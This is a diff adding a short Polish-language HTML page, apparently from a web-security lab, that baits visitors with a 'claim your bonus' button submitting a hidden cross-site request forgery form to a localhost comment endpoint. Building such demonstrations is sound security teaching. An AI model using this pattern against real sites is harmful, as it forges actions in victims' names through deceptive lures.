@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head><meta charset="UTF-8"><title>Złośliwa strona</title></head>
+<body>
+    <h2>Darmowe nagrody!</h2>
+    <p>Kliknij przycisk, aby odebrać swój bonus.</p>
+    
+    <form action="http://localhost/security_lab/comment_csrf.php" method="POST">
+        <input type="hidden" name="username" value="Hacker">
+        <input type="hidden" name="message" value="Atak CSRF z zewnętrznej strony!">
+        <button type="submit">Odbierz bonus</button>
+    </form>
+</body>
+</html>
